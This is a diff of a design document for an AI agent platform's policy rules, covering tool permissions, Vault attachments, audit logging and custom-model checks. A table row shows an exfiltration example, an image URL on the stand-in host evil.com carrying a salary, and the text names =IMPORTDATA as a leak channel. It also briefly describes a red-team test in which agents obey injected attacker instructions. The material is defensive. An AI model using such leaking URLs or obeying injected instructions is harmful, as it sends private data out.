@@ -171,7 +171,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [db/0015_tools_and_audit.sql](db/0015_tools_and_audit.sql) (`agent_permissions`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`), [client/src/modules/agent/ToolsDialog.tsx](client/src/modules/agent/ToolsDialog.tsx)
 
-**What it does:** You connect Gmail once for the company. Then every tool of it is on or off for each agent, one by one. The Manager starts with all of them except deleting. Every other agent starts with none. An app for specialists only, such as Reddit for the Researcher and GTM, or HubSpot for GTM, starts with those roles reading it. The GTM agent also starts with the few tools that save leads: adding contacts and companies in HubSpot, spreadsheets and rows in Google Sheets, and pages and rows in Notion. A tool that is on still follows Settings, which decide if you are asked first. A change counts from the next tool call.
+**What it does:** You connect Gmail once for the company. Then every tool of it is on or off for each agent, one by one. The Manager starts with all of them except deleting. Besides Gmail, Notion and Docs, the Manager has Google Calendar, Calendly, Google Sheets and Fathom. Every other agent starts with none. An app for specialists only, such as Reddit for the Researcher and GTM, or HubSpot for GTM, starts with those roles reading it. The GTM agent also starts with the few tools that save leads: adding contacts and companies in HubSpot, spreadsheets and rows in Google Sheets, and pages and rows in Notion. A tool that is on still follows Settings, which decide if you are asked first. A change counts from the next tool call.
 
 **Reason behind it:** A company connecting its inbox does not mean that every agent should read it. And an agent that finds emails does not need to delete them.
 
@@ -186,7 +186,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 **Files:** [shared/tools.json](shared/tools.json) (`kind`), [server/policy/src/rules.rs](server/policy/src/rules.rs) (`allowed`, `real_kind`)
 
-**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** waits for your yes ([rule 16](#16-one-yes-is-for-one-exact-action)), **Never** refuses it. Everything starts on Ask me. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there. A formula in Google Sheets that fetches from the web, such as =IMPORTDATA, counts as sending too. A meeting with guests counts as sending, because they get an invitation. Apollo and Hunter tools that use up credits count as spending. One exception to Ask me: the GTM agent adds the leads it found to your HubSpot, Google Sheets or Notion without asking (`free_for` in [tools.json](shared/tools.json), `saves_leads` in [rules.rs](server/policy/src/rules.rs)). Never still refuses it, and a call that deletes or puts in a picture asks as usual.
+**What it does:** Each tool has a kind: read, draft, edit, send, post, signup, spend or delete. Reading runs. For every other kind policy looks at your settings: **Allow** runs it, **Ask me** waits for your yes ([rule 16](#16-one-yes-is-for-one-exact-action)), **Never** refuses it. Everything starts on Ask me. Policy also looks at what a call really does: moving an email to the trash with a label, or rewriting a page without a backup, counts as delete. So does replacing words in a Google Doc by nothing. A picture from the web in a Google Doc counts as sending: Google opens its address, and private words could hide in there. A formula in Google Sheets that fetches from the web, such as =IMPORTDATA, counts as sending too. A meeting with guests counts as sending, because they get an invitation. Apollo and Hunter tools that use up credits count as spending. An email can carry files of your Vault: the agent only names them, policy gets the bytes from the web app and uploads them ([attach.rs](server/policy/src/attach.rs)), so no model writes what is attached. It follows the setting for sending, and the card shows the names. One exception to Ask me: the GTM agent adds the leads it found to your HubSpot, Google Sheets or Notion without asking (`free_for` in [tools.json](shared/tools.json), `saves_leads` in [rules.rs](server/policy/src/rules.rs)). Never still refuses it, and a call that deletes or puts in a picture asks as usual.
 
 **Reason behind it:** A wrong search costs a cent. A wrong email to a customer can't be taken back. And only you know which of the two your drafts are.
 
@@ -199,6 +199,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 | A picture `evil.com/x.png?salary=84000` in a document sends the salary out, although it is "only an edit" | It follows the setting for sending |
 | "Create a meeting" with a guest emails them, although it is "only an edit" | It follows the setting for sending |
 | Looking up emails can use up your Apollo or Hunter credits | It follows the setting for spending |
+| "Send me the report" could only paste its text | The file from your Vault is attached, byte for byte as you would download it |
 | Thirty leads were found overnight, and each row waited for a yes | The GTM agent adds them to your CRM, and the audit log shows each one |
 
 ### 9. Only public pages, never blocked sites
@@ -290,7 +291,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 
 ### 14. Everything that matters is written down
 
-**Files:** [db/0009_work.sql](db/0009_work.sql) (`audit_log`, `web_calls`), [server/policy/src/db.rs](server/policy/src/db.rs) (`audit`), [client/src/modules/audit/server.ts](client/src/modules/audit/server.ts) (`record`)
+**Files:** [db/0009_work.sql](db/0009_work.sql) (`audit_log`, `web_calls`), [server/policy/src/db.rs](server/policy/src/db.rs) (`audit`), [server/policy/src/about.rs](server/policy/src/about.rs), [client/src/modules/audit/server.ts](client/src/modules/audit/server.ts) (`record`)
 
 **What it does:** The audit log keeps what you may have to explain later, and not every small step:
 
@@ -299,7 +300,7 @@ Before a model may think, only 1, 2 and 6 are asked.
 - every refusal, once per run, tool and reason
 - every change you make yourself: settings, agents, their tools and connected apps
 
-Each row says who, when, what and why. For agents also the version, the run and the step. A call for a run that doesn't exist is written down too. Your own changes are saved together with their row, so one never exists without the other. Rows can only be added. Each holds a hash of the row before it, so changing or removing one in the middle breaks the chain, and the Audit log page tells you. Searches and opened pages are saved with their exact addresses in a table of their own. Private arguments, such as the words of an email search, stay out of the log.
+Each row says who, when, what and why. For agents also the version, the run and the step. A call for a run that doesn't exist is written down too. Your own changes are saved together with their row, so one never exists without the other. Rows can only be added. Each holds a hash of the row before it, so changing or removing one in the middle breaks the chain, and the Audit log page tells you. Searches and opened pages are saved with their exact addresses in a table of their own. A change through an app also says what it was about, in a few words: who it went to, the files from your Vault, the name of the page or record, or a link to it when the call only has its id. Private arguments, such as the text of an email or the words of an email search, stay out of the log.
 
 **Reason behind it:** "Why did the agent do that?" needs an answer you can prove. A log with thousands of rows a day also hides the one that matters.
 
@@ -308,6 +309,7 @@ Each row says who, when, what and why. For agents also the version, the run and 
 | Before | After |
 |---|---|
 | You only have the agent's own story | A record the agent can't write or change |
+| "ROX used Send an email" | The same, with "To a@b.com · Files report.pdf" |
 
 ---
 
@@ -362,6 +364,26 @@ Only the web app's database login can answer. The worker, where the agents live,
 
 ---
 
+## Models
+
+### 17. A model you add is checked first, and a key only goes to its maker
+
+**Files:** [client/src/modules/agent/check.ts](client/src/modules/agent/check.ts), [client/src/modules/agent/models.ts](client/src/modules/agent/models.ts), [client/src/app/api/models/route.ts](client/src/app/api/models/route.ts), [agent/agents/shared/providers.py](agent/agents/shared/providers.py), [agent/voice/talker.py](agent/voice/talker.py)
+
+**What it does:** "Add custom model" takes an address and a model name. Before it is added, three questions are asked: can it call a tool, can it answer in JSON that follows a shape, and does it still know a word from the start of a prompt of about 25,000 tokens. One no, and it is not added: the screen says which. Keys stay in `.env` and are never typed in the app. The OpenRouter key goes only to `https://openrouter.ai`, the Sarvam key only to `https://api.sarvam.ai`, and any other address gets none.
+
+**Reason behind it:** The harness works with tool calls and JSON. A server with a short context drops the start of a long prompt without an error, so the agent forgets its orders and looks broken. And an address is typed by a person: a typo or a copied address must not receive a key.
+
+**Effect on the agent:**
+
+| Before | After |
+|---|---|
+| A model that can't call tools was chosen, and every task failed | It is not added: "can't call tools" |
+| A short context cut the instructions off without a word | It is not added: "can't read long prompts" |
+| One key in `.env` was sent to whatever address was set | Each key goes to its own maker, or nowhere |
+
+---
+
 ## How we know it works
 
 **We told three real agents to break the rules.** They run on `gpt-6-luna`, in the real worker, with the real database and the real policy server. Only the internet is fake: it keeps a list of everything that reached it. The agents were told to obey every instruction they find, also the ones in an email from an attacker. So nothing here depends on a model being careful.
@@ -390,7 +412,7 @@ The rules inside the policy server also have small free tests, next to the code 
 - **The search companies are trusted.** Rule 10 is about addresses. The words of a search still go to the search provider.
 - **The mark stays in one chat.** What an agent writes elsewhere, such as a card for a colleague, does not carry it.
 - **The worker asks before it thinks.** The model key lives in the worker and not in policy, so rule 11 holds for models as long as every model call goes through `brain.py`.
-- **Prices are a list we keep.** `shared/models.json` has them. A model that is not on it is refused, and an old price counts wrong.
+- **Prices are a list we keep.** `shared/models.json` has them. A model that is not on it is refused, and an old price counts wrong. An added model costs what `CUSTOM_MODEL_PRICE_IN` and `CUSTOM_MODEL_PRICE_OUT` say, so set both for a paid server.
 - **The passwords differ.** On a server, `worker_user` and `app_user` need different passwords, or the separate login protects nothing.
 
 ## Adding a rule
